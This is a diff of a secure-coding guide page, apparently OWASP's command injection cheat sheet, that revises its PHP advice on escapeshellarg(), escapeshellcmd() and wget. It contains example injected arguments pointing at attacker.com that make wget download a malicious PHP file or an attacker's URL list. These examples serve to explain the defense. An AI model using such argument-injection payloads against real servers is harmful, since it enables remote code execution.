@@ -5142,27 +5142,28 @@ ERROR :
 </ul>
 <h3 id="php">PHP<a class="headerlink" href="#php" title="Permanent link">&para;</a></h3>
 <p>PHP exposes two helper functions when you must pass user input to a shell: <code>escapeshellarg()</code> and <code>escapeshellcmd()</code>.</p>
-<p><code>escapeshellarg()</code>:  Ensures the user can pass only one parameter to the command, cannot add extra parameters, and cannot execute a different command.</p>
+<p><code>escapeshellarg()</code>:  Ensures the user can pass only one parameter to the command, cannot add extra parameters, and cannot execute a different command. The program may still read that parameter as an option.</p>
 <p><code>escapeshellcmd()</code>: Ensures the user can execute only the intended command, can pass unlimited parameters, but cannot execute other commands.</p>
 <p>It is always preferable to use <code>escapeshellarg()</code> rather than <code>escapeshellcmd()</code> when dealing with user input.</p>
 <p>For example, consider this code using <code>wget</code> with <code>escapeshellcmd()</code>:</p>
 <div class="highlight"><pre><span></span><code><span class="x">$url = $_GET['url'];</span>
-<span class="x">$command = 'wget --directory-prefix=..\temp ' . $url;</span>
+<span class="x">$command = 'wget --directory-prefix=../temp ' . $url;</span>
 <span class="x">system(escapeshellcmd($command));</span>
 </code></pre></div>
 <p>If the user provides:</p>
 <div class="highlight"><pre><span></span><code>http://victim.com/download.php?url=--directory-prefix=. http://attacker.com/malicious.php
 </code></pre></div>
 <p><code>escapeshellcmd()</code> will still allow this extra parameter meaning the attacker can override the original <code>--directory-prefix</code> option, save the file in the current directory and then achieve remote command execution on the server.</p>
-<p>The safe approach is to use <code>escapeshellarg()</code> so that the URL is treated as a single argument:</p>
+<p>Use <code>escapeshellarg()</code> to keep the URL as a single argument, and put <code>--</code> before it so that <code>wget</code> <a href="https://man7.org/linux/man-pages/man1/wget.1.html">stops reading options</a>:</p>
 <div class="highlight"><pre><span></span><code><span class="x">$url = $_GET['url'];</span>
-<span class="x">$command = 'wget --directory-prefix=..\temp ' . escapeshellarg($url);</span>
+<span class="x">$command = 'wget --directory-prefix=../temp -- ' . escapeshellarg($url);</span>
 <span class="x">system($command);</span>
 </code></pre></div>
 <p>Now the malicious input becomes:</p>
-<div class="highlight"><pre><span></span><code>wget --directory-prefix=..\temp '--directory-prefix=. http://attacker.com/malicious.php'
+<div class="highlight"><pre><span></span><code>wget --directory-prefix=../temp -- '--directory-prefix=. http://attacker.com/malicious.php'
 </code></pre></div>
-<p>Here, the second <code>--directory-prefix</code> is part of the quoted string, not a real option, so the attack fails.</p>
+<p>Here, <code>wget</code> treats the quoted value as an invalid URL, so the attack fails. Quoting alone is not enough: without <code>--</code>, <code>wget</code> still reads a quoted value that starts with <code>-</code> as an option. For example, <code>--input-file=http://attacker.com/urls.txt</code> makes it fetch the URLs in the attacker's list.</p>
+<p><code>--</code> does not check where the URL points. Match the host exactly against an allowlist and apply <a href="Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html">SSRF protections</a>.</p>
 <p>In addition, it is good security practice to follow these recommendations:  </p>
 <ul>
 <li><strong>Hardcode the command</strong>: never allow the user to choose which executable to run.  </li>
